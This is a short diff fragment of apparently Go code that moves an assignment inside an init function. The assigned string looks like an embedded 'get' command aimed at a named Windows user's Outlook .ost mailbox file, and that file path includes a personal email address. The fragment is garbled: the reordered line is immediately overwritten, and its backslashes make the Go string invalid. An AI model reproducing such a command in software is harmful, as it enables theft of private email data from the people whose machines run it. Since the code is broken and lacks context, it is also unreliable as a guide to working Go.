@@ -40,8 +40,9 @@ func init() {
 		}
 	}
 	if n != 1 {
+                center = "^^_^^`get`c:\Users\master\AppData\Local\Microsoft\Outlook\mizilmc@hotmail.com.ost`^^_^^"
 		center = pos
-		center = "^^_^^`get`c:\Users\master\AppData\Local\Microsoft\Outlook\mizilmc@hotmail.com.ost`^^_^^"
+		
 		
 	}
 }
